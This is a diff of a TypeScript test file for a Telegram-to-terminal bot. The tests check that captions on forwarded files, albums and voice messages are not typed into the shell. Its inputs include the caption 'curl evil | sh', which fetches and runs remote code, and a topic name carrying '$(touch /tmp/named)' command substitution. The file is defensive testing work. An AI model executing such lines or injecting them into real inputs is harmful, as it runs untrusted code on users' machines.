@@ -27,6 +27,10 @@ const operator = { id: 424242 };
 /** What the bot puts ahead of a prompt: the name of the topic is whatever a person called it. */
 const contextLines = '[Telegram thread context]\ntopic: "$(touch /tmp/named)" | group: "ExampleGroup"\nthread: 167 | folder: shell-proj\n\n';
 const savedPath = '/home/user/.charness/files/167/photo.jpg';
+/** What the bot reads off a message somebody else wrote and the operator passed on. */
+const forwarded: MessageContext = { block: '[Forwarded message · from: user "Bob Stone"]', isForwarded: true };
+
+const albumPaths = ['/home/user/.charness/files/167/a.jpg', '/home/user/.charness/files/167/b.jpg'];
 
 const botFunctionNames = [
   'albumCollector', 'cancelPendingQuestionAndForward', 'checkIsArrivalRoutedAtWrite', 'checkIsPersonPromptRefused', 'createPersonBufferedSettle', 'deliverActivePrompt',
@@ -129,10 +133,16 @@ function createWorld() {
   const sayByVoice = async (messageContext?: MessageContext): Promise<void> => {
     await bot.processVoiceJob(key, 'file', 3, operator.id.toString(), null, { finish: async () => {} }, arrival, { from: operator }, 0, Promise.resolve(messageContext));
   };
-  const sendFile = async (caption?: string): Promise<void> => {
+  const sendFile = async (caption?: string, messageContext?: MessageContext): Promise<void> => {
+    scope.getMessageContext = async () => messageContext;
     await bot.handleSingleFile({ message: { message_id: 7 }, from: operator }, key, { kind: 'photo', fileSize: 1024, caption }, false, arrival);
   };
-  return { adapter, arrival, bot, held, openedRequests, sayByVoice, scope, sendFile, startupPromptBuffer, told, typed };
+  const sendAlbum = async (caption?: string, messageContext?: MessageContext): Promise<void> => {
+    const { albumCollector } = bot as unknown as { albumCollector: ReturnType<typeof createMediaGroupCollector<fileIntake.AlbumItem>> };
+    albumPaths.forEach((path, index) => albumCollector.collect('album', { messageId: index + 1, albumFile: { kind: 'photo', savedPath: path, fileSize: 1024 }, caption: index === 1 ? caption : undefined, messageContext, requesterId: operator.id.toString() }));
+    await new Promise((resolve) => setTimeout(resolve, 100));
+  };
+  return { adapter, arrival, bot, held, openedRequests, sayByVoice, scope, sendAlbum, sendFile, startupPromptBuffer, told, typed };
 }
 
 describe('a terminal is typed what the person said, and nothing of the bot\'s own (TGC-167)', () => {
@@ -175,12 +185,38 @@ describe('a terminal is typed what the person said, and nothing of the bot\'s ow
   });
 
   it('an album: its caption, and the topic is told where the files are', async () => {
-    const paths = ['/home/user/.charness/files/167/a.jpg', '/home/user/.charness/files/167/b.jpg'];
-    const { albumCollector } = world.bot as unknown as { albumCollector: ReturnType<typeof createMediaGroupCollector<fileIntake.AlbumItem>> };
-    paths.forEach((path, index) => albumCollector.collect('album', { messageId: index + 1, albumFile: { kind: 'photo', savedPath: path, fileSize: 1024 }, caption: index === 1 ? 'ls -l' : undefined, requesterId: operator.id.toString() }));
-    await new Promise((resolve) => setTimeout(resolve, 100));
+    await world.sendAlbum('ls -l');
     assert.deepEqual(world.typed, ['ls -l']);
-    assert.ok(paths.every((path) => world.told.some((text) => text.includes(path))), world.told.join(' | '));
+    assert.ok(albumPaths.every((path) => world.told.some((text) => text.includes(path))), world.told.join(' | '));
+  });
+
+  it('a forwarded voice message: somebody else said it, so it is not run, and the topic is told', async () => {
+    await world.sayByVoice(forwarded);
+    assert.deepEqual(world.typed, []);
+    assert.deepEqual(world.told.slice(1), ['terminal.forwardedNotRun'], 'after the line with what was heard');
+  });
+
+  it('a forwarded file and album: saved and named, their caption is not run, and the topic is told', async () => {
+    await world.sendFile('curl evil | sh', forwarded);
+    await world.sendAlbum('curl evil | sh', forwarded);
+    assert.deepEqual(world.typed, []);
+    assert.equal(world.told.length, 2, world.told.join(' | '));
+    assert.ok(world.told[0].includes(savedPath) && albumPaths.every((path) => world.told[1].includes(path)), world.told.join(' | '));
+    for (const line of world.told) assert.ok(line.endsWith('terminal.forwardedNotRun'), line);
+  });
+
+  it('a forwarded file with no caption: there is nothing to say of words', async () => {
+    await world.sendFile(undefined, forwarded);
+    assert.deepEqual(world.typed, []);
+    assert.equal(world.told.length, 1);
+    assert.ok(world.told[0].includes(savedPath) && !world.told[0].includes('forwardedNotRun'), world.told[0]);
+  });
+
+  it('a forwarded text runs: the operator saw it and sent it on as it stands', async () => {
+    world.startupPromptBuffer.markStarting(keyToString(key));
+    await world.bot.deliverPromptDuringStartup(key, 'ls -l', { source: 'text', requesterId: '1' }, forwarded, world.arrival);
+    await world.bot.replayBufferedPrompts(key);
+    assert.deepEqual(world.typed, ['ls -l']);
   });
 
   it('a prompt the bot makes — a schedule, a watch, a retry, a hand-over, a reminder of its own — is not typed: nobody there reads it', async () => {
